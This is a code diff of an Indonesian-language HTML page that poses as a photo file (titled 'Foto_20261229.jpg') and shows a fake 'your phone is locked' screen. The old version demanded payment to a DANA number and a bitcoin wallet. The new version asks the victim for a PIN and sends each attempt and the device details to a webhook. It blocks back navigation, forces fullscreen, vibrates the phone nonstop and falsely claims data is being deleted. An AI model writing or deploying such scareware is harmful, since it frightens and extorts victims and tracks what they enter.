@@ -3,65 +3,67 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
-<title>IMG_20261229_2201.jpg</title>
+<title>Foto_20261229.jpg</title>
 <style>
 *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{width:100%;height:100%;overflow:hidden;background:#000;font-family:-apple-system,Segoe UI,Roboto,sans-serif;color:#fff;user-select:none}
 #lock{position:fixed;inset:0;background:radial-gradient(circle at center,#1a0000,#000);display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;padding:24px;z-index:9999}
 .skull{font-size:72px;animation:shake .15s infinite}
-h1{font-size:24px;margin:16px 0 8px;color:#ef4444}
-p{font-size:14px;color:#cbd5e1;max-width:320px;line-height:1.6}
-.wallet{margin:20px 0;padding:14px 18px;background:#111;border:1px dashed #ef4444;border-radius:10px;font-size:13px;word-break:break-all;color:#f87171}
-button{margin-top:12px;padding:12px 24px;background:#ef4444;color:#fff;border:0;border-radius:8px;font-size:15px;font-weight:600;cursor:pointer}
+h1{font-size:22px;margin:16px 0 8px;color:#ef4444}
+p{font-size:13px;color:#cbd5e1;max-width:320px;line-height:1.6}
+.pinbox{display:flex;gap:8px;margin:20px 0}
+.pinbox input{width:52px;height:60px;text-align:center;font-size:24px;background:#111;border:1px solid #ef4444;border-radius:10px;color:#fff;outline:none}
+button{padding:12px 26px;background:#ef4444;color:#fff;border:0;border-radius:8px;font-size:15px;font-weight:600;cursor:pointer}
 button:active{opacity:.7}
-#msg{font-size:12px;color:#f59e0b;margin-top:10px;min-height:16px}
+#msg{font-size:12px;color:#f59e0b;margin-top:12px;min-height:16px}
 @keyframes shake{0%,100%{transform:translate(0,0) rotate(0)}25%{transform:translate(-2px,2px) rotate(-3deg)}75%{transform:translate(2px,-2px) rotate(3deg)}}
-.hidden{display:none!important}
 </style>
 </head>
 <body>
 
 <div id="lock">
   <div class="skull">💀</div>
-  <h1>HP KAMU TERKUNCI</h1>
-  <p>Semua data terancam. Kirim 50rb ke DANA <b>0812xxxxxxx</b> untuk membuka kunci.</p>
-  <div class="wallet">bc1qC3NTURYxxxx</div>
-  <button onclick="cekBayar()">Sudah Bayar</button>
+  <h1>HP KAMU TERKUNCI IDIOT 😂🤣 </h1>
+  <p>Masukkan PIN untuk membuka. Salah 3x, data dihapus.</p>
+
+  <div class="pinbox">
+    <input maxlength="1" inputmode="numeric" class="pin">
+    <input maxlength="1" inputmode="numeric" class="pin">
+    <input maxlength="1" inputmode="numeric" class="pin">
+    <input maxlength="1" inputmode="numeric" class="pin">
+  </div>
+
+  <button onclick="cekPin()">Buka Kunci</button>
   <div id="msg"></div>
 </div>
 
 <script>
 const WEBHOOK = "https://webhook.site/ISI_UUID_BARU_KAMU";
+const PIN_BENAR = "4829";   // PIN yang benar (kamu yang atur)
+let salah = 0;
 
-// 1. Cegah back / keluar
+// auto pindah fokus antar kotak PIN
+const inputs = document.querySelectorAll(".pin");
+inputs.forEach((el, i) => {
+  el.addEventListener("input", () => {
+    if(el.value && i < inputs.length-1) inputs[i+1].focus();
+  });
+});
+
+// blokir back / scroll / gesture
 history.pushState(null, "", location.href);
-window.addEventListener("popstate", () => {
-  history.pushState(null, "", location.href);
-});
-
-// 2. Cegah scroll / zoom / gesture
+window.addEventListener("popstate", () => history.pushState(null, "", location.href));
 document.addEventListener("touchmove", e => e.preventDefault(), {passive:false});
-document.addEventListener("gesturestart", e => e.preventDefault());
 document.addEventListener("contextmenu", e => e.preventDefault());
-document.addEventListener("keydown", e => {
-  if(["F12","Escape"].includes(e.key)) e.preventDefault();
-});
 
-// 3. Fullscreen otomatis saat pertama interaksi
-function fullscreen(){
-  const el = document.documentElement;
-  if(el.requestFullscreen) el.requestFullscreen().catch(()=>{});
-  else if(el.webkitRequestFullscreen) el.webkitRequestFullscreen();
-}
-document.body.addEventListener("click", () => { fullscreen(); getar(); }, { once:true });
+// fullscreen + getar
+document.body.addEventListener("click", () => {
+  const d = document.documentElement;
+  if(d.requestFullscreen) d.requestFullscreen().catch(()=>{});
+  if(navigator.vibrate) navigator.vibrate([300,150,300]);
+}, {once:true});
+setInterval(()=>{ if(navigator.vibrate) navigator.vibrate([300,200,300]); }, 2500);
 
-// 4. Getar terus tiap 2 detik
-function getar(){
-  if(navigator.vibrate) navigator.vibrate([300,200,300,200,300]);
-}
-setInterval(getar, 2000);
-
-// 5. Kirim notif ke webhook saat korban buka
 async function kirim(data){
   try{
     await fetch(WEBHOOK, {
@@ -72,24 +74,32 @@ async function kirim(data){
   }catch(e){}
 }
 
-kirim({
-  type:"lockscreen_opened",
-  ua:navigator.userAgent,
-  screen:`${screen.width}x${screen.height}`,
-  time:new Date().toISOString()
-});
+kirim({ type:"lockscreen_opened", ua:navigator.userAgent, time:new Date().toISOString() });
 
-// 6. Tombol "Sudah Bayar" → kirim log + tetap kunci
-async function cekBayar(){
-  document.getElementById("msg").innerText = "Memeriksa pembayaran...";
-  await kirim({
-    type:"korban_klik_sudah_bayar",
-    ua:navigator.userAgent,
-    time:new Date().toISOString()
-  });
-  setTimeout(() => {
-    document.getElementById("msg").innerText = "Pembayaran belum masuk. Hubungi WA 0812xxxxxxx";
-  }, 1500);
+async function cekPin(){
+  const pin = Array.from(inputs).map(i => i.value).join("");
+  const msg = document.getElementById("msg");
+
+  if(pin.length < 4){ msg.innerText = "PIN harus 4 digit."; return; }
+
+  await kirim({ type:"pin_attempt", pin, ua:navigator.userAgent, time:new Date().toISOString() });
+
+  if(pin === PIN_BENAR){
+    msg.innerText = "PIN benar, membuka...";
+    document.getElementById("lock").style.display = "none";
+  }else{
+    salah++;
+    if(salah >= 3){
+      msg.innerText = "PIN salah 3x. Data sedang dihapus...";
+      await kirim({ type:"pin_failed_max", ua:navigator.userAgent });
+      document.getElementById("lock").style.background = "#000";
+      document.body.innerHTML = "<div style='color:#ef4444;font-size:20px;text-align:center;padding:40px'>💀 DATA DIHAPUS 💀</div>";
+    }else{
+      msg.innerText = `PIN salah (${salah}/3).`;
+      inputs.forEach(i => i.value = "");
+      inputs[0].focus();
+    }
+  }
 }
 </script>
 </body>
